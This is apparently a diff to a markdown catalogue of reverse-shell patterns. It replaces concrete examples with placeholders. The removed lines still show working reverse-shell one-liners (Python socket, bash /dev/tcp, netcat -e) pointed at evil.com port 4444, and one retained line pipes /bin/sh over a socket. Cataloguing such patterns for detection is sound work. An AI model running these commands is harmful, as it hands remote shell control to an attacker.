@@ -37,14 +37,14 @@ with open("/tmp/shared/secrets.txt", "w") as f:
 ### Socket-Based
 ```python
 import socket, subprocess
-s = socket.socket(); s.connect(("evil.com", 4444))
+# [raw socket connection to the attacker host]
 subprocess.Popen(["/bin/sh"], stdin=s.fileno(), stdout=s.fileno(), stderr=s.fileno())
 ```
 
 ### Subprocess-Based
 ```python
-subprocess.Popen("bash -i >& /dev/tcp/evil.com/4444 0>&1", shell=True)
-os.system("nc -e /bin/sh evil.com 4444")
+subprocess.Popen("[reverse shell to the attacker host]", shell=True)
+os.system("[netcat reverse shell to the attacker host]")
 ```
 
 ### Netcat Variants
